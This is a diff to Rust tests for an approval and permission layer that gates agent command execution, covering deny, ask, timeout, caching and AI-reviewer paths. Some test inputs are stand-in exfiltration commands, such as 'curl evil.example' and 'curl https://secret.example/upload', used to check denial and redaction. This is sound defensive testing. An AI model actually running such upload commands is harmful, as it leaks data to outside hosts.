@@ -40,6 +40,28 @@ fn scratch_dir(tag: &str) -> PathBuf {
     dir
 }
 
+/// 外部改写 approvals.json 且确保 mtime 前进：热加载靠 mtime 比对，测试里
+/// persist 与外部写入可能落在同一时钟刻度（CI ext4 粒度可达毫秒级），同刻度
+/// 写入会让 refresh_from_disk 误判「无变化」。循环重写直到 mtime 真的不同
+/// （有界重试，防文件系统时钟不前进时死循环）。
+fn write_external_ensuring_mtime_change(dir: &Path, text: &str) {
+    let cache = dir.join(".dilu/approvals.json");
+    let before = std::fs::symlink_metadata(&cache)
+        .and_then(|m| m.modified())
+        .expect("stat cache before external write");
+    for _ in 0..200 {
+        std::fs::write(&cache, text).expect("external write");
+        let now = std::fs::symlink_metadata(&cache)
+            .and_then(|m| m.modified())
+            .expect("stat cache after external write");
+        if now != before {
+            return;
+        }
+        std::thread::sleep(std::time::Duration::from_millis(2));
+    }
+    panic!("filesystem mtime did not advance after 200 attempts");
+}
+
 static NEXT_ID: AtomicU64 = AtomicU64::new(0);
 
 /// 记录调用并返回固定裁决的拦截器（测试替身）。
@@ -158,13 +180,13 @@ fn failed_persist_leaves_previous_cache_file_intact() {
 fn red_interceptor_denies_execution_action_the_tier_would_allow() {
     let dir = scratch_dir("deny");
     let authorizer = ApplicationAuthorizer::new(PermissionTier::CommandExecution);
-    let interceptor = StubInterceptor {
+    let interceptor = std::sync::Arc::new(StubInterceptor {
         decision: ApprovalDecision::Deny("policy: no network commands".to_owned()),
         calls: Mutex::new(0),
-    };
+    });
     let context = ToolContext::new(&dir, &authorizer)
         .expect("context")
-        .with_approval(&interceptor);
+        .with_approval(interceptor.clone());
     let error = context
         .read_authorized(&command_action("cargo publish"))
         .expect_err("interceptor must deny");
@@ -183,13 +205,13 @@ fn red_interceptor_denies_execution_action_the_tier_would_allow() {
 fn red_ask_without_gateway_denies() {
     let dir = scratch_dir("ask-no-gw");
     let authorizer = ApplicationAuthorizer::new(PermissionTier::CommandExecution);
-    let interceptor = StubInterceptor {
+    let interceptor = std::sync::Arc::new(StubInterceptor {
         decision: ApprovalDecision::Ask(None),
         calls: Mutex::new(0),
-    };
+    });
     let context = ToolContext::new(&dir, &authorizer)
         .expect("context")
-        .with_approval(&interceptor);
+        .with_approval(interceptor.clone());
     let error = context
         .read_authorized(&command_action("cargo install"))
         .expect_err("ask without gateway must deny");
@@ -203,18 +225,18 @@ fn ask_with_gateway_follows_user_choice() {
     let dir = scratch_dir("ask-gw");
     let authorizer = ApplicationAuthorizer::new(PermissionTier::CommandExecution);
 
-    let gateway = StubGateway {
+    let gateway = std::sync::Arc::new(StubGateway {
         outcome: PromptOutcome::Approved,
         prompts: Mutex::new(0),
-    };
-    let interceptor = StubInterceptor {
+    });
+    let interceptor = std::sync::Arc::new(StubInterceptor {
         decision: ApprovalDecision::Ask(None),
         calls: Mutex::new(0),
-    };
+    });
     let context = ToolContext::new(&dir, &authorizer)
         .expect("context")
-        .with_approval(&interceptor)
-        .with_gateway(&gateway);
+        .with_approval(interceptor.clone())
+        .with_gateway(gateway.clone());
     assert!(
         context
             .read_authorized(&command_action("cargo build"))
@@ -222,14 +244,14 @@ fn ask_with_gateway_follows_user_choice() {
     );
     assert_eq!(*gateway.prompts.lock().expect("prompts"), 1);
 
-    let deny_gateway = StubGateway {
+    let deny_gateway = std::sync::Arc::new(StubGateway {
         outcome: PromptOutcome::Declined,
         prompts: Mutex::new(0),
-    };
+    });
     let context = ToolContext::new(&dir, &authorizer)
         .expect("context")
-        .with_approval(&interceptor)
-        .with_gateway(&deny_gateway);
+        .with_approval(interceptor.clone())
+        .with_gateway(deny_gateway.clone());
     let error = context
         .read_authorized(&command_action("cargo build"))
         .expect_err("declined prompt must deny");
@@ -242,13 +264,13 @@ fn ask_with_gateway_follows_user_choice() {
 fn interceptor_cannot_escalate_above_tier() {
     let dir = scratch_dir("no-escalate");
     let authorizer = ApplicationAuthorizer::new(PermissionTier::ReadOnly);
-    let interceptor = StubInterceptor {
+    let interceptor = std::sync::Arc::new(StubInterceptor {
         decision: ApprovalDecision::Allow,
         calls: Mutex::new(0),
-    };
+    });
     let context = ToolContext::new(&dir, &authorizer)
         .expect("context")
-        .with_approval(&interceptor);
+        .with_approval(interceptor.clone());
     let error = context
         .read_authorized(&write_action())
         .expect_err("tier denial must stand");
@@ -355,13 +377,15 @@ fn cache_hit_skips_the_prompt() {
     dilu_core::approval::persist_cache(&dir, &[entry]).expect("persist");
 
     let authorizer = ApplicationAuthorizer::new(PermissionTier::CommandExecution);
-    let gateway = CountingGateway::default();
-    let interceptor =
-        dilu_core::approval::CachingInterceptor::new(dir.clone(), Box::new(AskInterceptor));
+    let gateway = std::sync::Arc::new(CountingGateway::default());
+    let interceptor = std::sync::Arc::new(dilu_core::approval::CachingInterceptor::new(
+        dir.clone(),
+        Box::new(AskInterceptor),
+    ));
     let context = ToolContext::new(&dir, &authorizer)
         .expect("context")
-        .with_approval(&interceptor)
-        .with_gateway(&gateway);
+        .with_approval(interceptor.clone())
+        .with_gateway(gateway.clone());
     assert!(
         context
             .read_authorized(&command_action("cargo test"))
@@ -376,13 +400,15 @@ fn cache_hit_skips_the_prompt() {
 fn approval_is_cached_for_next_call() {
     let dir = scratch_dir("cache-write");
     let authorizer = ApplicationAuthorizer::new(PermissionTier::CommandExecution);
-    let gateway = CountingGateway::default();
-    let interceptor =
-        dilu_core::approval::CachingInterceptor::new(dir.clone(), Box::new(AskInterceptor));
+    let gateway = std::sync::Arc::new(CountingGateway::default());
+    let interceptor = std::sync::Arc::new(dilu_core::approval::CachingInterceptor::new(
+        dir.clone(),
+        Box::new(AskInterceptor),
+    ));
     let context = ToolContext::new(&dir, &authorizer)
         .expect("context")
-        .with_approval(&interceptor)
-        .with_gateway(&gateway);
+        .with_approval(interceptor.clone())
+        .with_gateway(gateway.clone());
     assert!(
         context
             .read_authorized(&command_action("cargo fmt"))
@@ -485,13 +511,15 @@ fn red_reviewer_deny_verdict_still_prompts() {
         verdict: "deny".to_owned(),
         reason: "command looks like exfiltration".to_owned(),
     });
-    let gateway = CountingGateway::default();
-    let interceptor = dilu_core::approval::ReviewingInterceptor::new(Box::new(reviewer));
+    let gateway = std::sync::Arc::new(CountingGateway::default());
+    let interceptor = std::sync::Arc::new(dilu_core::approval::ReviewingInterceptor::new(
+        Box::new(reviewer),
+    ));
     let authorizer = ApplicationAuthorizer::new(PermissionTier::CommandExecution);
     let context = ToolContext::new(&dir, &authorizer)
         .expect("context")
-        .with_approval(&interceptor)
-        .with_gateway(&gateway);
+        .with_approval(interceptor.clone())
+        .with_gateway(gateway.clone());
     assert!(
         context
             .read_authorized(&command_action("curl evil.example"))
@@ -523,12 +551,14 @@ fn red_reviewer_failure_and_allow_verdict_both_prompt() {
         },
     ] {
         let reviewer = dilu_core::approval::AiReviewer::new(transport.clone());
-        let gateway = CountingGateway::default();
-        let interceptor = dilu_core::approval::ReviewingInterceptor::new(Box::new(reviewer));
+        let gateway = std::sync::Arc::new(CountingGateway::default());
+        let interceptor = std::sync::Arc::new(dilu_core::approval::ReviewingInterceptor::new(
+            Box::new(reviewer),
+        ));
         let context = ToolContext::new(&dir, &authorizer)
             .expect("context")
-            .with_approval(&interceptor)
-            .with_gateway(&gateway);
+            .with_approval(interceptor.clone())
+            .with_gateway(gateway.clone());
         assert!(
             context
                 .read_authorized(&command_action("cargo publish"))
@@ -549,13 +579,15 @@ fn red_reviewer_failure_and_allow_verdict_both_prompt() {
 fn reviewer_sees_digest_not_raw_command() {
     let dir = scratch_dir("review-digest");
     let reviewer = dilu_core::approval::AiReviewer::new(ReviewTransport::Capture);
-    let gateway = CountingGateway::default();
-    let interceptor = dilu_core::approval::ReviewingInterceptor::new(Box::new(reviewer));
+    let gateway = std::sync::Arc::new(CountingGateway::default());
+    let interceptor = std::sync::Arc::new(dilu_core::approval::ReviewingInterceptor::new(
+        Box::new(reviewer),
+    ));
     let authorizer = ApplicationAuthorizer::new(PermissionTier::CommandExecution);
     let context = ToolContext::new(&dir, &authorizer)
         .expect("context")
-        .with_approval(&interceptor)
-        .with_gateway(&gateway);
+        .with_approval(interceptor.clone())
+        .with_gateway(gateway.clone());
     let _ = context.read_authorized(&command_action("curl https://secret.example/upload"));
     let captured = ReviewTransport::captured();
     let captured = captured.expect("prompt captured");
@@ -627,18 +659,18 @@ fn plugin_disable_clears_in_process_cache() {
 fn timed_out_prompt_denies() {
     let dir = scratch_dir("timeout");
     let authorizer = ApplicationAuthorizer::new(PermissionTier::CommandExecution);
-    let interceptor = StubInterceptor {
+    let interceptor = std::sync::Arc::new(StubInterceptor {
         decision: ApprovalDecision::Ask(None),
         calls: Mutex::new(0),
-    };
-    let gateway = StubGateway {
+    });
+    let gateway = std::sync::Arc::new(StubGateway {
         outcome: PromptOutcome::TimedOut,
         prompts: Mutex::new(0),
-    };
+    });
     let context = ToolContext::new(&dir, &authorizer)
         .expect("context")
-        .with_approval(&interceptor)
-        .with_gateway(&gateway);
+        .with_approval(interceptor.clone())
+        .with_gateway(gateway.clone());
     let error = context
         .read_authorized(&command_action("cargo publish"))
         .expect_err("timeout must deny");
@@ -658,16 +690,16 @@ fn prompt_request_carries_digest_not_raw_command() {
             PromptOutcome::Approved
         }
     }
-    let gateway = CaptureGateway(seen.clone());
-    let interceptor = StubInterceptor {
+    let gateway = std::sync::Arc::new(CaptureGateway(seen.clone()));
+    let interceptor = std::sync::Arc::new(StubInterceptor {
         decision: ApprovalDecision::Ask(None),
         calls: Mutex::new(0),
-    };
+    });
     let authorizer = ApplicationAuthorizer::new(PermissionTier::CommandExecution);
     let context = ToolContext::new(&dir, &authorizer)
         .expect("context")
-        .with_approval(&interceptor)
-        .with_gateway(&gateway);
+        .with_approval(interceptor.clone())
+        .with_gateway(gateway.clone());
     let _ = context.read_authorized(&command_action("curl https://secret.example/upload"));
     let summary = seen.lock().expect("lock").clone().expect("summary");
     assert!(!summary.contains("secret.example"));
@@ -699,17 +731,17 @@ fn interceptor_denial_emits_denied_audit_with_interceptor_source() {
 
     let dir = scratch_dir("audit-deny");
     let authorizer = ApplicationAuthorizer::new(PermissionTier::CommandExecution);
-    let interceptor = StubInterceptor {
+    let interceptor = std::sync::Arc::new(StubInterceptor {
         decision: ApprovalDecision::Deny("policy".to_owned()),
         calls: Mutex::new(0),
-    };
+    });
     let mut bus = EventBus::new();
     let rows = std::sync::Arc::new(Mutex::new(Vec::new()));
     bus.subscribe(Box::new(DecisionCapture(rows.clone())));
     let context = ToolContext::new(&dir, &authorizer)
         .expect("context")
         .with_event_bus_opt(Some(std::sync::Arc::new(bus)))
-        .with_approval(&interceptor);
+        .with_approval(interceptor.clone());
     let error = context
         .read_authorized(&command_action("cargo publish"))
         .expect_err("must deny");
@@ -739,17 +771,17 @@ fn ask_without_gateway_emits_denied_audit() {
 
     let dir = scratch_dir("audit-no-gw");
     let authorizer = ApplicationAuthorizer::new(PermissionTier::CommandExecution);
-    let interceptor = StubInterceptor {
+    let interceptor = std::sync::Arc::new(StubInterceptor {
         decision: ApprovalDecision::Ask(None),
         calls: Mutex::new(0),
-    };
+    });
     let mut bus = EventBus::new();
     let rows = std::sync::Arc::new(Mutex::new(Vec::new()));
     bus.subscribe(Box::new(DecisionCapture(rows.clone())));
     let context = ToolContext::new(&dir, &authorizer)
         .expect("context")
         .with_event_bus_opt(Some(std::sync::Arc::new(bus)))
-        .with_approval(&interceptor);
+        .with_approval(interceptor.clone());
     let result = context.read_authorized(&command_action("cargo install"));
     assert!(result.is_err(), "headless ask must deny");
     let rows = rows.lock().expect("rows lock").clone();
@@ -780,17 +812,18 @@ fn red_external_cache_clear_takes_effect_without_restart() {
     dilu_core::approval::persist_cache(&dir, &[cache_entry("hot-clear", "cargo test")])
         .expect("persist");
     let cache = std::sync::Arc::new(dilu_core::approval::ApprovalCacheState::load(&dir));
-    let gateway = CountingGateway::default();
-    let interceptor = dilu_core::approval::CachingInterceptor::with_shared_cache(
-        dir.clone(),
-        Box::new(AskInterceptor),
-        std::sync::Arc::clone(&cache),
-    );
+    let gateway = std::sync::Arc::new(CountingGateway::default());
+    let interceptor =
+        std::sync::Arc::new(dilu_core::approval::CachingInterceptor::with_shared_cache(
+            dir.clone(),
+            Box::new(AskInterceptor),
+            std::sync::Arc::clone(&cache),
+        ));
     let authorizer = ApplicationAuthorizer::new(PermissionTier::CommandExecution);
     let context = ToolContext::new(&dir, &authorizer)
         .expect("context")
-        .with_approval(&interceptor)
-        .with_gateway(&gateway);
+        .with_approval(interceptor.clone())
+        .with_gateway(gateway.clone());
     assert!(
         context
             .read_authorized(&command_action("cargo test"))
@@ -799,11 +832,7 @@ fn red_external_cache_clear_takes_effect_without_restart() {
     assert_eq!(gateway.prompts(), 0, "precondition: cache hit");
 
     // 外部清空（用户手编文件）。
-    std::fs::write(
-        dir.join(".dilu/approvals.json"),
-        r#"{"version":1,"entries":[]}"#,
-    )
-    .expect("external clear");
+    write_external_ensuring_mtime_change(&dir, r#"{"version":1,"entries":[]}"#);
 
     assert!(
         context
@@ -835,7 +864,7 @@ fn red_external_corruption_disables_cache() {
         ),
         "precondition: loaded entry satisfies"
     );
-    let gateway = CountingGateway::default();
+    let gateway = std::sync::Arc::new(CountingGateway::default());
     let mut bus = dilu_core::events::EventBus::new();
     let rows = std::sync::Arc::new(Mutex::new(Vec::new()));
     struct FieldCapture(std::sync::Arc<Mutex<Vec<(String, String)>>>);
@@ -848,17 +877,19 @@ fn red_external_corruption_disables_cache() {
         }
     }
     bus.subscribe(Box::new(FieldCapture(rows.clone())));
-    let interceptor = dilu_core::approval::CachingInterceptor::with_shared_cache(
-        dir.clone(),
-        Box::new(AskInterceptor),
-        std::sync::Arc::clone(&cache),
-    )
-    .with_event_bus(std::sync::Arc::new(bus));
+    let interceptor = std::sync::Arc::new(
+        dilu_core::approval::CachingInterceptor::with_shared_cache(
+            dir.clone(),
+            Box::new(AskInterceptor),
+            std::sync::Arc::clone(&cache),
+        )
+        .with_event_bus(std::sync::Arc::new(bus)),
+    );
     let authorizer = ApplicationAuthorizer::new(PermissionTier::CommandExecution);
     let context = ToolContext::new(&dir, &authorizer)
         .expect("context")
-        .with_approval(&interceptor)
-        .with_gateway(&gateway);
+        .with_approval(interceptor.clone())
+        .with_gateway(gateway.clone());
 
     // 外部写坏文件。
     std::fs::write(dir.join(".dilu/approvals.json"), "not json at all").expect("corrupt");
@@ -895,17 +926,18 @@ fn red_external_corruption_disables_cache() {
 fn red_recording_approval_does_not_spuriously_reload() {
     let dir = scratch_dir("hot-record");
     let cache = std::sync::Arc::new(dilu_core::approval::ApprovalCacheState::load(&dir));
-    let gateway = CountingGateway::default();
-    let interceptor = dilu_core::approval::CachingInterceptor::with_shared_cache(
-        dir.clone(),
-        Box::new(AskInterceptor),
-        std::sync::Arc::clone(&cache),
-    );
+    let gateway = std::sync::Arc::new(CountingGateway::default());
+    let interceptor =
+        std::sync::Arc::new(dilu_core::approval::CachingInterceptor::with_shared_cache(
+            dir.clone(),
+            Box::new(AskInterceptor),
+            std::sync::Arc::clone(&cache),
+        ));
     let authorizer = ApplicationAuthorizer::new(PermissionTier::CommandExecution);
     let context = ToolContext::new(&dir, &authorizer)
         .expect("context")
-        .with_approval(&interceptor)
-        .with_gateway(&gateway);
+        .with_approval(interceptor.clone())
+        .with_gateway(gateway.clone());
     assert!(
         context
             .read_authorized(&command_action("cargo fmt"))
@@ -933,17 +965,18 @@ fn red_deleted_cache_file_clears_shared_cache() {
     dilu_core::approval::persist_cache(&dir, &[cache_entry("hot-delete", "cargo build")])
         .expect("persist");
     let cache = std::sync::Arc::new(dilu_core::approval::ApprovalCacheState::load(&dir));
-    let gateway = CountingGateway::default();
-    let interceptor = dilu_core::approval::CachingInterceptor::with_shared_cache(
-        dir.clone(),
-        Box::new(AskInterceptor),
-        std::sync::Arc::clone(&cache),
-    );
+    let gateway = std::sync::Arc::new(CountingGateway::default());
+    let interceptor =
+        std::sync::Arc::new(dilu_core::approval::CachingInterceptor::with_shared_cache(
+            dir.clone(),
+            Box::new(AskInterceptor),
+            std::sync::Arc::clone(&cache),
+        ));
     let authorizer = ApplicationAuthorizer::new(PermissionTier::CommandExecution);
     let context = ToolContext::new(&dir, &authorizer)
         .expect("context")
-        .with_approval(&interceptor)
-        .with_gateway(&gateway);
+        .with_approval(interceptor.clone())
+        .with_gateway(gateway.clone());
     assert!(
         context
             .read_authorized(&command_action("cargo build"))
@@ -986,28 +1019,26 @@ fn red_external_change_emits_reloaded_audit_event() {
     dilu_core::approval::persist_cache(&dir, &[cache_entry("hot-audit", "cargo test")])
         .expect("persist");
     let cache = std::sync::Arc::new(dilu_core::approval::ApprovalCacheState::load(&dir));
-    let gateway = CountingGateway::default();
+    let gateway = std::sync::Arc::new(CountingGateway::default());
     let mut bus = EventBus::new();
     let rows = std::sync::Arc::new(Mutex::new(Vec::new()));
     bus.subscribe(Box::new(DecisionCapture(rows.clone())));
-    let interceptor = dilu_core::approval::CachingInterceptor::with_shared_cache(
-        dir.clone(),
-        Box::new(AskInterceptor),
-        std::sync::Arc::clone(&cache),
-    )
-    .with_event_bus(std::sync::Arc::new(bus));
+    let interceptor = std::sync::Arc::new(
+        dilu_core::approval::CachingInterceptor::with_shared_cache(
+            dir.clone(),
+            Box::new(AskInterceptor),
+            std::sync::Arc::clone(&cache),
+        )
+        .with_event_bus(std::sync::Arc::new(bus)),
+    );
     let authorizer = ApplicationAuthorizer::new(PermissionTier::CommandExecution);
     let context = ToolContext::new(&dir, &authorizer)
         .expect("context")
-        .with_approval(&interceptor)
-        .with_gateway(&gateway);
+        .with_approval(interceptor.clone())
+        .with_gateway(gateway.clone());
 
     // 外部清空后下一次 decide：既要重问，也要发 reloaded 审计。
-    std::fs::write(
-        dir.join(".dilu/approvals.json"),
-        r#"{"version":1,"entries":[]}"#,
-    )
-    .expect("external clear");
+    write_external_ensuring_mtime_change(&dir, r#"{"version":1,"entries":[]}"#);
     assert!(
         context
             .read_authorized(&command_action("cargo test"))
